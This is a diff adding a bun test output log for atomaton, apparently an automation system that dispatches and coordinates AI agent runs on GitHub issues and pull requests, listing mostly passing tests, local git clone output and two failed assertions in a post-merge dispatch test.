@@ -1,0 +1,1832 @@
+bun test v1.4.2 (744846f84)
+
+src/entrypoints/machinery/aggregate-sub-issues.test.ts:
+(pass) aggregate-sub-issues.ts > posts a progress comment and returns early when siblings remain open [98.50ms]
+(pass) aggregate-sub-issues.ts > edits the child's report instead of posting a second comment when the report is there [100.13ms]
+
+src/entrypoints/machinery/ask-again.test.ts:
+(pass) ask-again.ts > the second turn's report becomes the run's, on its exit code [33.23ms]
+(pass) ask-again.ts > a rejected first message is replaced by a second that is one call, and that call is the run's [32.45ms]
+(pass) ask-again.ts > a loop abort's exit is replaced by the turn whose report is published [32.27ms]
+(pass) ask-again.ts > a second closing message that breaks the rule has its calls refused [32.45ms]
+(pass) ask-again.ts > a second closing message no reader could start has its calls refused [32.28ms]
+(pass) ask-again.ts > a person's stop during the second turn keeps the report and adds what the turn wrote [23.83ms]
+(pass) ask-again.ts > a person's stop during a second turn that wrote nothing leaves the report as it was [19.30ms]
+(pass) ask-again.ts > a second attempt that failed leaves the first ending standing, and restores the session [18.48ms]
+(pass) ask-again.ts > a machinery failure of the script's own is loud, not a quiet second turn [19.23ms]
+(pass) ask-again.ts > no agent name is refused before anything is launched [10.03ms]
+(pass) ask-again.ts > a caller that leaves an argument out is refused, not defaulted [10.17ms]
+
+src/entrypoints/machinery/auto-merge.test.ts:
+(pass) auto-merge > a marked release pull request the machinery opened, touching only the bump's files, is merged [95.36ms]
+(pass) auto-merge > a marked pull request a person opened is labelled waiting-for-person with the condition, and not merged [117.38ms]
+(pass) auto-merge > a marked pull request touching other files is labelled waiting-for-person with the files, and not merged [118.07ms]
+(pass) auto-merge > a marked update pull request the update workflow vouched for is merged with the update token, whatever files it carries [95.23ms]
+
+src/entrypoints/machinery/check-ending.test.ts:
+(pass) check-ending.ts > an agent and a person is the message the rule exists for [10.12ms]
+(pass) check-ending.ts > one agent is a call and is allowed [9.88ms]
+(pass) check-ending.ts > one person is a call and is allowed [9.82ms]
+(pass) check-ending.ts > two people are two calls [9.66ms]
+(pass) check-ending.ts > nobody is allowed [9.65ms]
+(pass) check-ending.ts > a directive naming no definition is a line no reader would start [10.06ms]
+(pass) check-ending.ts > and on its own it is the whole problem [9.85ms]
+(pass) check-ending.ts > a stranger is not a call [9.86ms]
+(pass) check-ending.ts > a missing list makes a mention nobody's call [9.53ms]
+
+src/entrypoints/machinery/check-sub-issue-closure.test.ts:
+(pass) check-sub-issue-closure.ts > detects a sub-issue and reports its parent [22.11ms]
+(pass) check-sub-issue-closure.ts > reports is_sub_issue=false when GitHub says the issue has no parent [16.52ms]
+(pass) check-sub-issue-closure.ts > does not ask whether a merged PR closed the issue, and writes no closed_via_pr [22.65ms]
+(pass) check-sub-issue-closure.ts > a parent that could not be read fails rather than passing as 'not a sub-issue' [15.52ms]
+
+src/entrypoints/machinery/checkout-branch.test.ts:
+To /tmp/atomaton-checkout-JGV2EX/remote.git
+ * [new branch]      main -> main
+To /tmp/atomaton-checkout-JGV2EX/remote.git
+   9842aaf..653435a  main -> main
+Cloning into '/tmp/atomaton-checkout-JGV2EX/work'...
+done.
+HEAD is now at 9842aaf the commit a job-start snapshot would hold
+(pass) the branch a `pr` run pushes to > re-labels the tip this step fetched, not the commit the job started on (#301) [65.13ms]
+To /tmp/atomaton-checkout-GBF2H3/remote.git
+ * [new branch]      main -> main
+To /tmp/atomaton-checkout-GBF2H3/remote.git
+   9842aaf..653435a  main -> main
+Cloning into '/tmp/atomaton-checkout-GBF2H3/work'...
+done.
+HEAD is now at 9842aaf the commit a job-start snapshot would hold
+(pass) the branch a `pr` run pushes to > with no branch resolved it stays detached and says so [49.10ms]
+To /tmp/atomaton-checkout-RhYEGr/remote.git
+ * [new branch]      main -> main
+To /tmp/atomaton-checkout-RhYEGr/remote.git
+   9842aaf..653435a  main -> main
+Cloning into '/tmp/atomaton-checkout-RhYEGr/work'...
+done.
+HEAD is now at 9842aaf the commit a job-start snapshot would hold
+(pass) the branch a `pr` run pushes to > a branch this repository does not have leaves the run detached rather than dead [52.03ms]
+To /tmp/atomaton-checkout-ENOBHU/remote.git
+ * [new branch]      main -> main
+To /tmp/atomaton-checkout-ENOBHU/remote.git
+   9842aaf..653435a  main -> main
+To /tmp/atomaton-checkout-ENOBHU/remote.git
+ * [new branch]      atomaton/issue-9 -> atomaton/issue-9
+Cloning into '/tmp/atomaton-checkout-ENOBHU/work'...
+done.
+HEAD is now at 9842aaf the commit a job-start snapshot would hold
+(pass) the branch an `issue` run starts from > a resumed branch is checked out and published [65.35ms]
+To /tmp/atomaton-checkout-PLJv0C/remote.git
+ * [new branch]      main -> main
+To /tmp/atomaton-checkout-PLJv0C/remote.git
+   9842aaf..653435a  main -> main
+Cloning into '/tmp/atomaton-checkout-PLJv0C/work'...
+done.
+HEAD is now at 9842aaf the commit a job-start snapshot would hold
+(pass) the branch an `issue` run starts from > the base branch is checked out without being published as BRANCH [56.45ms]
+To /tmp/atomaton-checkout-tUQOqz/remote.git
+ * [new branch]      main -> main
+To /tmp/atomaton-checkout-tUQOqz/remote.git
+   45b3e40..079cd93  main -> main
+To /tmp/atomaton-checkout-tUQOqz/remote.git
+ * [new branch]      atomaton/issue-9 -> atomaton/issue-9
+Cloning into '/tmp/atomaton-checkout-tUQOqz/work'...
+done.
+HEAD is now at 45b3e40 the commit a job-start snapshot would hold
+(pass) the branch an `issue` run starts from > a stacked start is detached on the parent's tip and publishes no BRANCH [67.12ms]
+To /tmp/atomaton-checkout-TVDI2p/remote.git
+ * [new branch]      main -> main
+To /tmp/atomaton-checkout-TVDI2p/remote.git
+   45b3e40..079cd93  main -> main
+To /tmp/atomaton-checkout-TVDI2p/remote.git
+ * [new branch]      atomaton/issue-9 -> atomaton/issue-9
+Cloning into '/tmp/atomaton-checkout-TVDI2p/work'...
+done.
+HEAD is now at 45b3e40 the commit a job-start snapshot would hold
+(pass) the branch an `issue` run starts from > a resume wins over the base, so a run never re-starts on the base [65.32ms]
+To /tmp/atomaton-checkout-tLt9aV/remote.git
+ * [new branch]      main -> main
+To /tmp/atomaton-checkout-tLt9aV/remote.git
+   45b3e40..079cd93  main -> main
+Cloning into '/tmp/atomaton-checkout-tLt9aV/work'...
+done.
+HEAD is now at 45b3e40 the commit a job-start snapshot would hold
+(pass) the branch an `issue` run starts from > with neither, the run stays where it is and nothing is published [48.88ms]
+To /tmp/atomaton-checkout-U4cUOb/remote.git
+ * [new branch]      main -> main
+To /tmp/atomaton-checkout-U4cUOb/remote.git
+   45b3e40..079cd93  main -> main
+Cloning into '/tmp/atomaton-checkout-U4cUOb/work'...
+done.
+HEAD is now at 45b3e40 the commit a job-start snapshot would hold
+(pass) the branch an `issue` run starts from > a resolved branch that origin does not have fails the step [49.44ms]
+
+src/entrypoints/machinery/claim-turn.test.ts:
+(pass) raceOutcome > a claim with nothing older on the same ask holds the turn [0.08ms]
+(pass) raceOutcome > an older claim on the same ask wins, and this run backs off [0.18ms]
+(pass) raceOutcome > a claim on a DIFFERENT ask does not back this one off [0.03ms]
+(pass) raceOutcome > a claim newer than mine is not consulted — only the older one holds [0.02ms]
+(pass) raceOutcome > the fix cycle: the re-validated run claims the fresh push comment, not the pushing run's ask [0.03ms]
+(pass) raceOutcome > two runs for one push comment race on it the way they race on a command [0.04ms]
+(pass) raceOutcome > only took tags count: a remark that mentions an ask is not a claim [0.01ms]
+(pass) raceOutcome > a took tag quoted in a fenced sample does not back this run off [0.05ms]
+(pass) raceOutcome > an older claim whose run has finished does not back this run off [0.09ms]
+(pass) raceOutcome > an older claim whose run may still be working backs this run off [0.03ms]
+(pass) raceOutcome > a claim that names no run, or a run nobody could ask about, still blocks [0.05ms]
+(pass) raceOutcome > without the lookup the comparison is the strict older-id one [0.04ms]
+(pass) raceOutcome > an older claim whose finished run ANSWERED the ask backs this run off [0.07ms]
+(pass) raceOutcome > an ending for another ask, or from another run, leaves the dead claim dead [0.09ms]
+(pass) raceOutcome > an ending quoted in a fenced sample has answered nothing [0.14ms]
+(pass) claimCommentBody > the claim is machinery bookkeeping: excluded from the model's context [0.02ms]
+(pass) claimCommentBody > the claim also carries a line a person can read, under the tags (#349) [0.02ms]
+(pass) claimCommentBody > the visible line is prose only: it claims the turn and moves nothing else [0.13ms]
+(pass) claimOnMarkerBody > appends the claim under the marker instead of writing a second comment [0.05ms]
+(pass) claimOnMarkerBody > the marker's llm-context stays exactly as its writer set it [0.07ms]
+(pass) claimOnMarkerBody > a claim on one marker does not read as a claim on another ask [0.02ms]
+(pass) claimOnMarkerBody on a patrol restart's marker > keeps the request line and the patrol's record, so one claim leaves one counted attempt [0.13ms]
+(pass) claim-turn.ts on a dispatch marker > appends the claim to the marker and posts no second comment [55.58ms]
+(pass) claim-turn.ts on a dispatch marker > on a pull request the claim records the head it started on > a head that could be read is written on the claim [61.41ms]
+(pass) claim-turn.ts on a dispatch marker > on a pull request the claim records the head it started on > a head that could not be read still leaves the claim, without a head [60.66ms]
+(pass) claim-turn.ts on a dispatch marker > a pull request merged before the claim: the claim is released, no agent turn, nothing is posted [66.53ms]
+(pass) claim-turn.ts on a dispatch marker > an event on the node or an ancestor between the dispatch and the claim > itself closed: the claim is released and nothing is posted [116.80ms]
+(pass) claim-turn.ts on a dispatch marker > an event on the node or an ancestor between the dispatch and the claim > itself stopped after the ask: the claim is released and nothing is posted [121.35ms]
+(pass) claim-turn.ts on a dispatch marker > an event on the node or an ancestor between the dispatch and the claim > itself stopped before the ask: the run goes on [115.37ms]
+(pass) claim-turn.ts on a dispatch marker > an event on the node or an ancestor between the dispatch and the claim > its parent closed: the claim is released and nothing is posted [117.72ms]
+(pass) claim-turn.ts on a dispatch marker > an event on the node or an ancestor between the dispatch and the claim > its parent stopped after the ask: the claim is released and nothing is posted [122.91ms]
+(pass) claim-turn.ts on a dispatch marker > an event on the node or an ancestor between the dispatch and the claim > its parent stopped before the ask: the run goes on [117.65ms]
+(pass) claim-turn.ts on a dispatch marker > an event on the node or an ancestor between the dispatch and the claim > its grandparent closed: the claim is released and nothing is posted [114.61ms]
+(pass) claim-turn.ts on a dispatch marker > an event on the node or an ancestor between the dispatch and the claim > its grandparent stopped after the ask: the claim is released and nothing is posted [121.48ms]
+(pass) claim-turn.ts on a dispatch marker > an event on the node or an ancestor between the dispatch and the claim > its grandparent stopped before the ask: the run goes on [114.41ms]
+(pass) claim-turn.ts on a dispatch marker > backs off without touching a marker another run already claimed [31.53ms]
+(pass) claim-turn.ts on a dispatch marker > leaves an earlier attempt's claim in place when the same run is re-run [31.31ms]
+(pass) claim-turn.ts on a dispatch marker > does not take over a marker whose finished holder answered the ask [26.04ms]
+(pass) claim-turn.ts on a dispatch marker > a re-run whose earlier attempt answered the ask backs off instead of repeating it [25.48ms]
+(pass) claim-turn.ts on a dispatch marker > takes the line over when the holder finished without answering [60.39ms]
+(pass) claim-turn.ts on a dispatch marker > backs off when another run's claim overwrote this one between the edit and the read [37.50ms]
+(pass) claim-turn.ts on a dispatch marker > a person's comment is never edited: the claim is still posted as its own comment [54.89ms]
+(pass) claim-turn.ts with no ask comment (a body-started run mints its ask) > mints a dispatch marker and claims it in place; the ask output names the minted id [1097.56ms]
+(pass) claim-turn.ts with no ask comment (a body-started run mints its ask) > a pull request run mints a marker that says pull request [50.28ms]
+(pass) claim-turn.ts with no ask comment (a body-started run mints its ask) > refuses to mint without an agent: an ask no reader could route is not minted [18.46ms]
+(pass) claim-turn.ts with no ask comment (a body-started run mints its ask) > a marker that never becomes visible fails the step rather than claiming blind [7057.02ms]
+(pass) claim-turn.ts sweeps the commands this claim was not for > an older command this claim proves nobody will take up is left, with a notice [79.48ms]
+(pass) claim-turn.ts sweeps the commands this claim was not for > a command asking for the agent this run is stays — this run is its execution [56.69ms]
+(pass) claim-turn.ts sweeps the commands this claim was not for > the ask being claimed is never removed, whoever wrote it [56.69ms]
+(pass) claim-turn.ts sweeps the commands this claim was not for > an older command another run already took up stays — it is the record of that run [69.89ms]
+(pass) claim-turn.ts sweeps the commands this claim was not for > an older remark with no command in it is left alone [56.32ms]
+
+src/entrypoints/machinery/clone-declared-repositories.test.ts:
+(pass) clone-declared-repositories.ts > clones each declared repository shallow into the clone root [9.34ms]
+(pass) clone-declared-repositories.ts > a failed clone is a warning and exit 0, and the next one is still tried [8.99ms]
+(pass) clone-declared-repositories.ts > a directory that is already there is not cloned over [7.74ms]
+(pass) clone-declared-repositories.ts > a declaration that cannot be used is a warning, and the good entries still run [8.48ms]
+(pass) clone-declared-repositories.ts > a defaults file that is not there is a warning, not a failed step [7.38ms]
+(pass) clone-declared-repositories.ts > a defaults file that declares nothing says so and clones nothing [7.77ms]
+
+src/entrypoints/machinery/close-with-remove-branch.test.ts:
+(pass) close-with-remove-branch.ts > deletes the branches of the issue and of what is under it, names them, closes as not planned, and starts the close workflow [145.48ms]
+(pass) close-with-remove-branch.ts > a pull request thread is told no, and nothing is read or touched [28.71ms]
+(pass) close-with-remove-branch.ts > a run anywhere in the tree refuses it and says to stop first [102.84ms]
+(pass) close-with-remove-branch.ts > a branch that cannot be deleted leaves the issue open [78.73ms]
+(pass) close-with-remove-branch.ts > a branch list that cannot be read deletes nothing and closes nothing [71.96ms]
+(pass) close-with-remove-branch.ts > an issue with no branch left is just closed [83.83ms]
+
+src/entrypoints/machinery/config-failure-modes.test.ts:
+(pass) merge-tool-packages.ts > a missing config installs the shipped packages and says nothing [14.31ms]
+(pass) merge-tool-packages.ts > a broken config fails the step, naming the file and the parse error [13.65ms]
+(pass) read-secret-names.ts > a config that is not there declares nothing and does not fail [13.83ms]
+(pass) read-secret-names.ts > a broken config fails the step instead of declaring nothing [13.58ms]
+(pass) write-tools-file.ts > a missing config fails with its own sentence [13.48ms]
+(pass) write-tools-file.ts > a broken config fails with a different sentence [13.85ms]
+(pass) write-tools-file.ts > a config that parses to nothing writes the shipped tools and exits 0 [14.10ms]
+(pass) write-metrics-report.ts > a missing config does not fail the report [19.52ms]
+(pass) write-metrics-report.ts > a broken config fails the step [18.93ms]
+(pass) validate-deliverable.ts > a tree with no release manifest cannot be checked [26.12ms]
+(pass) validate-deliverable.ts > reports a tree with no config.yaml as missing it [25.38ms]
+(pass) validate-deliverable.ts > reports a broken config.yaml as invalid YAML [25.80ms]
+(pass) validate-deliverable.ts > a check that could not be performed writes down why, and still writes the report [25.84ms]
+(pass) validate-deliverable.ts > a check that ran leaves the reason empty [25.85ms]
+(pass) validate-deliverable.ts > reports a tree whose agent definitions are not a directory as one it cannot check [25.89ms]
+
+src/entrypoints/machinery/decide-reask.test.ts:
+(pass) decide-reask.ts > a failed first turn is never asked [38.54ms]
+(pass) decide-reask.ts > a closing message no reader could start is asked to be written again [46.91ms]
+(pass) decide-reask.ts > and with no time left its calls are refused without a second turn [38.53ms]
+(pass) decide-reask.ts > and nor is a run the person stopped [37.94ms]
+(pass) decide-reask.ts > a breaking ending with no time left refuses its calls without a second turn [38.62ms]
+(pass) decide-reask.ts > a breaking ending is rejected in the session, and a second turn is asked for [46.86ms]
+(pass) decide-reask.ts > a run that stopped on a sentence is not asked any more [38.00ms]
+(pass) decide-reask.ts > a run the loop guard stopped is asked for one more turn [46.47ms]
+(pass) decide-reask.ts > a loop abort with no time left keeps the first turn's ending [37.69ms]
+(pass) decide-reask.ts > a loop ending with no verdict is treated as it is today [38.76ms]
+(pass) decide-reask.ts > a caller that leaves an argument out is refused, not defaulted [22.75ms]
+(pass) decide-reask.ts > the thread decides whether this run may be asked at all > a thread nobody can read asks nothing [37.62ms]
+(pass) decide-reask.ts > the thread decides whether this run may be asked at all > a claim another run took asks nothing [37.32ms]
+(pass) decide-reask.ts > the thread decides whether this run may be asked at all > a closed node asks nothing [38.29ms]
+
+src/entrypoints/machinery/decide-turn-ending.test.ts:
+(pass) decide-turn-ending.ts > the run's own account > a failed outcome is `failed`, whatever the thread says [72.76ms]
+(pass) decide-turn-ending.ts > the run's own account > a run that said nothing is published as such [69.80ms]
+(pass) decide-turn-ending.ts > the run's own account > and a run that did leave a report is finished [69.13ms]
+(pass) decide-turn-ending.ts > the run's own account > a stopped run is `stopped`, even with a run on its way [71.65ms]
+(pass) decide-turn-ending.ts > who runs next, read off the ending comment > this run's own `atomaton:next` is what dispatches [72.17ms]
+(pass) decide-turn-ending.ts > who runs next, read off the ending comment > a hand-off another run wrote is not this run's dispatch [71.12ms]
+(pass) decide-turn-ending.ts > who runs next, read off the ending comment > an ending that named nobody dispatches nobody [71.12ms]
+(pass) decide-turn-ending.ts > who runs next, read off the ending comment > a name that no longer resolves to an agent is not a hand-off [70.78ms]
+(pass) decide-turn-ending.ts > who runs next, read off the ending comment > the chain's limit publishes who would have run, and dispatches nobody [70.64ms]
+(pass) decide-turn-ending.ts > the dispatch still on its way, off the thread > an unclaimed ask and a live run hold the node, and hand nobody anything [71.23ms]
+(pass) decide-turn-ending.ts > the dispatch still on its way, off the thread > a listing that could not be read does not change the ending [54.64ms]
+(pass) decide-turn-ending.ts > the park, read off the issue tree > work open under the node keeps the guard [137.99ms]
+(pass) decide-turn-ending.ts > the park, read off the issue tree > an open child nobody started does not park the node [106.91ms]
+(pass) decide-turn-ending.ts > the park, read off the issue tree > a tree nobody could read parks, and holds the node [64.45ms]
+(pass) decide-turn-ending.ts > the park, read off the issue tree > no children open is not a park [71.90ms]
+(pass) decide-turn-ending.ts > the park, read off the issue tree > a hand-off outranks the park, and the node stays held [108.66ms]
+(pass) decide-turn-ending.ts > the checks a pull request still owes > a required check still running is the wait, and asks for the arm [105.12ms]
+(pass) decide-turn-ending.ts > the checks a pull request still owes > checks that landed are not a wait [106.56ms]
+(pass) decide-turn-ending.ts > the checks a pull request still owes > a failing required check is a judgement, not a wait [106.39ms]
+(pass) decide-turn-ending.ts > the checks a pull request still owes > a closed node is a judgement delivered, whatever the checks said [105.03ms]
+(pass) decide-turn-ending.ts > a node nobody could read still decides an ending rather than failing [33.89ms]
+
+src/entrypoints/machinery/dispatch-agent.test.ts:
+(pass) dispatch-agent.ts > an open target is dispatched, with every field the runner takes [61.44ms]
+(pass) dispatch-agent.ts > --fulfils names the request on the marker, and an absent one names nothing [129.59ms]
+(pass) dispatch-agent.ts > reads the thread through the placeholder when no --repo is given [61.91ms]
+(pass) dispatch-agent.ts > a request already outstanding is refused, and the marker is removed [92.56ms]
+(pass) dispatch-agent.ts > a closed target is refused, and the refusal is not a failure [37.15ms]
+(pass) dispatch-agent.ts > a refused hand-off writes the refused ending and releases the node [73.96ms]
+(pass) dispatch-agent.ts > a dispatch GitHub rejects fails the step [63.36ms]
+(pass) dispatch-agent.ts > a rejected dispatch takes its marker back and settles the handover with the cause [125.68ms]
+(pass) dispatch-agent.ts > a rate limit is retried until the dispatch takes, and nothing is posted [1075.72ms]
+(pass) dispatch-agent.ts > a transient refusal that outlasts the bound is left for the patrol, and nothing is posted [3087.47ms]
+(pass) dispatch-agent.ts > what it refuses to dispatch > a name that is not an agent name [24.07ms]
+(pass) dispatch-agent.ts > what it refuses to dispatch > a type that is neither issue nor pr [22.63ms]
+(pass) dispatch-agent.ts > what it refuses to dispatch > a number that is not one [23.03ms]
+(pass) dispatch-agent.ts > what it refuses to dispatch > no context for a person to read [22.83ms]
+(pass) dispatch-agent.ts > what it refuses to dispatch > a --fulfils that is not a comment id [23.22ms]
+(pass) a verdict that started nobody (#1230) > a request the thread has moved past leaves the step green, and the hold comes down [70.30ms]
+(pass) a verdict that started nobody (#1230) > a body that no longer asks for the agent posts the notice, fails the step, and drops the hold [74.16ms]
+(pass) a verdict that started nobody (#1230) > the same dispatch goes out when the body still asks for that agent [62.23ms]
+(pass) a verdict that started nobody (#1230) > a claim that names no request is refused as unusable arguments [23.37ms]
+(pass) dispatch-agent.ts and the handover judgment (#998) > a run that claimed the ask after the record stands the label move down (#1040's corner) [100.71ms]
+(pass) dispatch-agent.ts and the handover judgment (#998) > a newer dispatch on the thread stands the label move down [102.59ms]
+(pass) dispatch-agent.ts and the handover judgment (#998) > a refusal that wrote no record stands the label move down [3113.95ms]
+(pass) dispatch-agent.ts and the handover judgment (#998) > an unconfirmed dispatch whose record is the newest word moves the labels [8177.27ms]
+(pass) dispatch-agent.ts and the handover judgment (#998) > a word that lands between the poll and the judgment stands the label move down [3120.65ms]
+(pass) dispatch-agent.ts and the handover judgment (#998) > an unconfirmed dispatch with a newer claim on the ask moves nothing [8144.63ms]
+(pass) dispatch-agent.ts --to-parent (#1551) > a closed sub-issue's hand-off reaches its open parent [108.35ms]
+(pass) dispatch-agent.ts --to-parent (#1551) > a closed parent is still refused, on the parent, carrying the chain identity [88.28ms]
+(pass) dispatch-agent.ts --to-parent (#1551) > an open sub-issue's hand-off stays on the sub-issue [123.99ms]
+(pass) dispatch-agent.ts --to-parent (#1551) > a closed root issue's hand-off stays on the issue and is refused there [80.28ms]
+(pass) dispatch-agent.ts --to-parent (#1551) > a root issue's hand-off stays on the issue [94.02ms]
+
+src/entrypoints/machinery/dispatch-busy.test.ts:
+(pass) a person's command on a node with work under it > is refused while the child is running, and says which and how to stop it [169.10ms]
+(pass) a person's command on a node with work under it > is refused while the child is stopped but still finishing its step, and says which and how to stop it [167.98ms]
+(pass) a person's command on a node with work under it > is refused while the child is asked for and not yet claimed, and says which and how to stop it [190.65ms]
+(pass) a person's command on a node with work under it > is refused while only a grandchild is running [238.67ms]
+(pass) a person's command on a node with work under it > starts once the child has stopped and finished [197.22ms]
+(pass) a person's command on a node with work under it > starts over a claim whose run is over [199.76ms]
+(pass) a person's command on a node with work under it > starts when the child reported, though its run is still finishing [157.53ms]
+(pass) a person's command on a node with work under it > is refused when the child's thread cannot be read [119.62ms]
+(pass) claim-turn gives the claim back when a child was asked for after the dispatch [159.66ms]
+
+src/entrypoints/machinery/dispatch-cd.test.ts:
+(pass) dispatch-cd.ts > the deployment is started at the default branch, with the branch as an input [35.71ms]
+(pass) dispatch-cd.ts > a default branch that has not got the input yet is dispatched the old way [35.76ms]
+(pass) dispatch-cd.ts > a read that could not answer counts as the old way, which every repository had [36.51ms]
+(pass) dispatch-cd.ts > a project's own deployment workflow is started at the branch it names [27.31ms]
+
+src/entrypoints/machinery/dispatch-deploy-entry.test.ts:
+(pass) dispatch-deploy-entry.ts > a push to the default branch starts the deployment, with the ref and the delta [28.25ms]
+(pass) dispatch-deploy-entry.ts > a tag a pattern claims starts the deployment for that tag [27.50ms]
+(pass) dispatch-deploy-entry.ts > a push no entry covers starts nothing, and is green [21.37ms]
+(pass) dispatch-deploy-entry.ts > a tag no pattern claims starts nothing [21.61ms]
+(pass) dispatch-deploy-entry.ts > a branch an `on_tag` entry ships is started even with nothing deploying on merge [28.00ms]
+(pass) dispatch-deploy-entry.ts > a project naming its own deployment workflow gets nothing [20.86ms]
+(pass) dispatch-deploy-entry.ts > a `deploy` section that cannot be read fails rather than answering nothing [21.49ms]
+(pass) dispatch-deploy-entry.ts > a refused dispatch fails [28.46ms]
+
+src/entrypoints/machinery/dispatch-if-siblings-done.test.ts:
+(pass) dispatch-if-siblings-done.ts > dispatches the atomaton once all siblings are done [128.52ms]
+(pass) dispatch-if-siblings-done.ts > skips dispatch when the aggregation marker is already present [27.44ms]
+(pass) dispatch-if-siblings-done.ts > does nothing when siblings are still open [27.71ms]
+
+src/entrypoints/machinery/dispatch-new-tags.test.ts:
+(pass) dispatch-new-tags.ts > a tag the deployment created starts a deploy run for that tag [46.61ms]
+(pass) dispatch-new-tags.ts > a project's own deployment workflow is the one started, and gets no `trigger` [47.02ms]
+(pass) dispatch-new-tags.ts > several are dispatched, one run each [63.30ms]
+(pass) dispatch-new-tags.ts > it waits for the dispatched run, and reads how it ended [45.41ms]
+(pass) dispatch-new-tags.ts > the wait for the dispatched run > a run still in progress spends the whole bound, then reports what it saw [60.11ms]
+(pass) dispatch-new-tags.ts > the wait for the dispatched run > a run that finishes before the bound is published, not reported unreadable [54.21ms]
+(pass) dispatch-new-tags.ts > the wait for the dispatched run > a read that never produced the run still says how many polls and where to look [59.68ms]
+(pass) dispatch-new-tags.ts > a tag deployment that ended red fails this job [45.67ms]
+(pass) dispatch-new-tags.ts > a run that never appears fails rather than reporting success [39.13ms]
+(pass) dispatch-new-tags.ts > a deployment that tagged nothing dispatches nothing [28.21ms]
+(pass) dispatch-new-tags.ts > a repository with no tags at all is not a repository that just made none [25.96ms]
+(pass) dispatch-new-tags.ts > what it refuses to do quietly > a tag list that could not be read fails [26.37ms]
+(pass) dispatch-new-tags.ts > what it refuses to do quietly > a refused dispatch fails, after trying every tag [38.91ms]
+(pass) dispatch-new-tags.ts > what it refuses to do quietly > a `before` that is not a list of tags fails rather than comparing against nothing [19.82ms]
+(pass) runWaitOptions > an interval that is not set is the default, not zero [0.10ms]
+(pass) runWaitOptions > an interval that is set is honoured [0.02ms]
+(pass) runWaitOptions > zero and nonsense fall back to the default [0.02ms]
+(pass) parseBefore > an empty argument is an empty list, not a failure [0.04ms]
+(pass) parseBefore > a list of strings is the list [0.02ms]
+(pass) parseBefore > anything else is null [0.06ms]
+
+src/entrypoints/machinery/dispatch-post-merge.test.ts:
+90 |       { match: ["issue", "comment"] },
+91 |       { match: ["workflow", "run"] },
+92 |       open,
+93 |     ]);
+94 |     expect(r.status).toBe(0);
+95 |     expect(r.output).toContain("reinvoked=true");
+                          ^
+error: expect(received).toContain(expected)
+
+Expected to contain: "reinvoked=true"
+Received: "reinvoked=false\n"
+
+      at <anonymous> (/home/runner/work/atomaton/atomaton/src/entrypoints/machinery/dispatch-post-merge.test.ts:95:22)
+(fail) dispatch-post-merge.ts > re-invokes the origin agent when the parent is open [88.29ms]
+(pass) dispatch-post-merge.ts > does not decide on the payload's copy of the body [32.79ms]
+153 |         "<!-- atomaton:parent-issue=17 -->",
+154 |         "<!-- atomaton:origin-agent=engineer -->",
+155 |       ],
+156 |     });
+157 |     expect(r.status).toBe(0);
+158 |     expect(r.output).toContain("reinvoked=true");
+                           ^
+error: expect(received).toContain(expected)
+
+Expected to contain: "reinvoked=true"
+Received: "reinvoked=false\n"
+
+      at <anonymous> (/home/runner/work/atomaton/atomaton/src/entrypoints/machinery/dispatch-post-merge.test.ts:158:22)
+(fail) dispatch-post-merge.ts > re-invokes the agent a tag on the thread names, when the body names none [89.40ms]
+(pass) dispatch-post-merge.ts > a person's comment does not decide the handoff [34.25ms]
+(pass) dispatch-post-merge.ts > does not re-invoke anyone when the pull request has no parent [33.71ms]
+(pass) dispatch-post-merge.ts > does not re-invoke anyone when the parent is already closed [39.36ms]
+(pass) dispatch-post-merge.ts > stands down so the aggregate job runs when no origin agent is tagged [39.52ms]
+
+src/entrypoints/machinery/dispatch-pr-validation.test.ts:
+To /tmp/atomaton-dispatch-validation-cAUVx5/remote.git
+ * [new branch]      main -> main
+To /tmp/atomaton-dispatch-validation-cAUVx5/remote.git
+ * [new branch]      atomaton/issue-9 -> atomaton/issue-9
+Cloning into '/tmp/atomaton-dispatch-validation-cAUVx5/work'...
+done.
+(pass) dispatch-pr-validation.ts > a branch this repository has is resolved and handed to validation [106.24ms]
+To /tmp/atomaton-dispatch-validation-8yqXlI/remote.git
+ * [new branch]      main -> main
+Cloning into '/tmp/atomaton-dispatch-validation-8yqXlI/work'...
+done.
+(pass) dispatch-pr-validation.ts > a fork's head is refused, nothing is dispatched, and the person is told [57.68ms]
+To /tmp/atomaton-dispatch-validation-MoACAG/remote.git
+ * [new branch]      main -> main
+Cloning into '/tmp/atomaton-dispatch-validation-MoACAG/work'...
+done.
+(pass) dispatch-pr-validation.ts > a head branch this repository does not have is refused rather than passed on [60.60ms]
+To /tmp/atomaton-dispatch-validation-QHRMRj/remote.git
+ * [new branch]      main -> main
+To /tmp/atomaton-dispatch-validation-QHRMRj/remote.git
+ * [new branch]      atomaton/issue-9 -> atomaton/issue-9
+Cloning into '/tmp/atomaton-dispatch-validation-QHRMRj/work'...
+done.
+(pass) dispatch-pr-validation.ts > a branch passed in is dispatched as given, without reading the pull request [94.77ms]
+To /tmp/atomaton-dispatch-validation-iJNXbp/remote.git
+ * [new branch]      main -> main
+To /tmp/atomaton-dispatch-validation-iJNXbp/remote.git
+ * [new branch]      release/v0.24.0 -> release/v0.24.0
+Cloning into '/tmp/atomaton-dispatch-validation-iJNXbp/work'...
+done.
+(pass) dispatch-pr-validation.ts > the release workflow's call -- a branch, no ask, a person asked -- is dispatched [96.50ms]
+(pass) dispatch-pr-validation.ts > a missing number is a usage error, not a resolution [19.94ms]
+
+src/entrypoints/machinery/expire-checks-wait.test.ts:
+(pass) checksWaitExpiredNotice > never writes the `/<agent>` placeholder into the thread [0.23ms]
+(pass) checksWaitExpiredNotice > names the person, says why the wait ended, and that nothing is coming [0.04ms]
+(pass) checksWaitExpiredNotice > closes the turn as returned, and is not an agent's result [0.03ms]
+(pass) the run's own state in a no-conclusion notice (#1158) > a run still in the queue is called queued, and never in progress [0.06ms]
+(pass) the run's own state in a no-conclusion notice (#1158) > a run that was still going says so [0.02ms]
+(pass) the run's own state in a no-conclusion notice (#1158) > a run that has finished is reported with what it concluded [0.02ms]
+(pass) the run's own state in a no-conclusion notice (#1158) > a run that finished with no conclusion is reported as such [0.02ms]
+(pass) the run's own state in a no-conclusion notice (#1158) > a run that could not be read is reported as unread, not as missing [0.02ms]
+(pass) the run's own state in a no-conclusion notice (#1158) > a validation that named no run says that, rather than guessing one [0.02ms]
+(pass) the run's own state in a no-conclusion notice (#1158) > every arm says the wait's own verdict closed the check [0.03ms]
+(pass) the run's own state in a no-conclusion notice (#1158) > a not-armed notice keeps its own words and describes no run [0.02ms]
+(pass) checksWaitWrite > a thread that could not be read writes nothing [0.27ms]
+(pass) checksWaitReturnRecord > carries the head and the returned ending, and repeats no prose [0.04ms]
+(pass) expire-checks-wait.ts > hands the node to a person: the two labels move together [136.02ms]
